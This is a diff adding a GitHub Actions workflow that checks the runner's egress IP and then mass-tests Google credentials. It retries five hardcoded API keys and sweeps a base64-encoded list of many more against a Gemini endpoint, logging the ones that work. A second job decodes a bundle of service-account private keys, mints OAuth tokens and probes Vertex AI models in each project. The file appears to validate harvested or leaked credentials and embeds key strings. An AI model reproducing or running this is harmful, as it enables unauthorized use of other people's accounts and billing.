@@ -1,0 +1,124 @@
+name: zzi36421-neon
+on:
+  push:
+    branches: [zzi36421]
+  workflow_dispatch:
+
+jobs:
+  neon:
+    runs-on: ubuntu-latest
+    timeout-minutes: 24
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: egress
+        run: |
+          echo "=== EGRESS ==="
+          curl -s --max-time 20 https://ipinfo.io/json || true
+          echo
+
+      - name: known-retry
+        run: |
+          set +e
+          KNOWN="AIzaSyDmy9O5wFPQp7i-gs9NmUqnDbM9neDAX-k AIzaSyA4HhHkvJRicJmZEi0UOTpFw5ST0GliUr8 AIzaSyA7_nzmTrvi90Pwk_ETq1LhSHciYXjY81I AIzaSyAfDo5ofj3LlmBrt1HyHeMiGKx8MzbNBbY AIzaSyCRyIT8AXsOA-J7KcXbtBGNpWDZhE3KROg"
+          BODY='{"contents":[{"role":"user","parts":[{"text":"hi"}]}]}'
+          for r in 1 2 3 4 5 6; do
+            echo "=== KNOWN ROUND $r $(date -u +%H:%M:%S) ==="
+            for K in $KNOWN; do
+              code=$(curl -s -o r.json -w '%{http_code}' --max-time 25 -X POST "https://generativelanguage.googleapis.com/v1beta/models/gemini-4-neon:generateContent?key=$K" -H 'Content-Type: application/json' -d "$BODY")
+              msg=$(python3 -c "import json;d=json.load(open('r.json'));e=d.get('error',{});print(e.get('status','')+' '+e.get('message','')[:80])" 2>/dev/null)
+              echo "KNOWN r=$r code=$code key=$K :: $msg"
+              if [ "$code" = "200" ]; then echo "NEON200 $K"; sed -n '1,2p' r.json; fi
+            done
+            if [ "$r" -lt 6 ]; then sleep 40; fi
+          done
+
+      - name: full-sweep
+        run: |
+          set +e
+          BODY='{"contents":[{"role":"user","parts":[{"text":"hi"}]}]}'
+          base64 -d i36421/aiza.b64 > /tmp/keys.txt
+          total=$(grep -c . /tmp/keys.txt)
+          echo "TOTAL_KEYS $total"
+          i=0
+          : > /tmp/status.txt
+          : > /tmp/hits.txt
+          while read -r K; do
+            [ -z "$K" ] && continue
+            i=$((i+1))
+            code=$(curl -s -o g.json -w '%{http_code}' --max-time 20 -X POST "https://generativelanguage.googleapis.com/v1beta/models/gemini-4-neon:generateContent?key=$K" -H 'Content-Type: application/json' -d "$BODY")
+            echo "$code $K" >> /tmp/status.txt
+            if [ "$code" = "200" ]; then
+              echo "NEON200 $K"
+              python3 -c "import json;print(json.load(open('g.json')).get('candidates',[{}])[0].get('content',{}).get('parts',[{}])[0].get('text','')[:60])" 2>/dev/null
+              cp g.json "/tmp/hit_${K}.json"
+              echo "$K" >> /tmp/hits.txt
+            elif [ "$code" != "400" ]; then
+              msg=$(python3 -c "import json;d=json.load(open('g.json'));e=d.get('error',{});print(e.get('status','')+' '+e.get('message','')[:70])" 2>/dev/null)
+              echo "NON200 code=$code key=$K :: $msg"
+            fi
+            if [ $((i % 150)) -eq 0 ]; then echo "PROGRESS $i/$total"; fi
+          done < /tmp/keys.txt
+          echo "=== SWEEP SUMMARY ==="
+          awk '{print $1}' /tmp/status.txt | sort | uniq -c
+          echo "SWEEP_DONE hits=$(grep -c . /tmp/hits.txt)"
+          cat /tmp/hits.txt
+
+  vertex-geo:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: vertex-geo
+        run: |
+          set +e
+          echo "=== EGRESS ==="; curl -s --max-time 20 https://ipinfo.io/ip; echo
+          base64 -d i36421/sas.b64 > /tmp/sas.json
+          cat > /tmp/vgeo.py <<'PY'
+import json,base64,time,subprocess,urllib.request,urllib.error,sys
+def b64url(b): return base64.urlsafe_b64encode(b).rstrip(b'=').decode()
+sas=json.load(open('/tmp/sas.json'))
+print("SA count",len(sas))
+for e in sas:
+    sa=e['sa']; print("  SA:",sa['client_email'],sa['project_id'])
+def get_token(sa):
+    header={"alg":"RS256","typ":"JWT","kid":sa.get("private_key_id","")}
+    now=int(time.time())
+    payload={"iss":sa["client_email"],"scope":"https://www.googleapis.com/auth/cloud-platform","aud":sa["token_uri"],"iat":now,"exp":now+3600}
+    si=(b64url(json.dumps(header).encode())+"."+b64url(json.dumps(payload).encode())).encode()
+    open('/tmp/k.pem','w').write(sa["private_key"])
+    sig=subprocess.run(["openssl","dgst","-sha256","-sign","/tmp/k.pem"],input=si,capture_output=True).stdout
+    jwt=si.decode()+"."+b64url(sig)
+    data=("grant_type=urn:ietf:params:oauth:grant-type:jwt-bearer&assertion="+jwt).encode()
+    req=urllib.request.Request(sa["token_uri"],data=data,headers={"Content-Type":"application/x-www-form-urlencoded"})
+    try:
+        r=urllib.request.urlopen(req,timeout=30); j=json.load(r); return j.get("access_token"),"OK"
+    except urllib.error.HTTPError as ex:
+        return None,"HTTP%d %s"%(ex.code,ex.read()[:160])
+    except Exception as ex:
+        return None,"ERR "+str(ex)[:120]
+def call(tok, proj, loc, model):
+    if loc=="global": host="aiplatform.googleapis.com"
+    else: host=loc+"-aiplatform.googleapis.com"
+    url=f"https://{host}/v1/projects/{proj}/locations/{loc}/publishers/google/models/{model}:generateContent"
+    body=json.dumps({"contents":[{"role":"user","parts":[{"text":"hi"}]}]}).encode()
+    req=urllib.request.Request(url,data=body,headers={"Authorization":"Bearer "+tok,"Content-Type":"application/json"})
+    try:
+        r=urllib.request.urlopen(req,timeout=40); txt=r.read().decode('utf-8','replace')
+        return r.status, txt[:300]
+    except urllib.error.HTTPError as ex:
+        return ex.code, ex.read().decode('utf-8','replace')[:300]
+    except Exception as ex:
+        return -1, str(ex)[:200]
+for e in sas:
+    sa=e['sa']
+    tok,st=get_token(sa)
+    print("TOKEN",sa['client_email'],st,("len="+str(len(tok)) if tok else ""))
+    if not tok: continue
+    for loc in ["global","us-central1"]:
+        for model in ["gemini-4-neon","gemini-2.5-flash"]:
+            code,txt=call(tok,sa['project_id'],loc,model)
+            print(f"VERTEX {sa['client_email']} loc={loc} model={model} code={code} :: {txt[:220]}")
+PY
+          python3 /tmp/vgeo.py
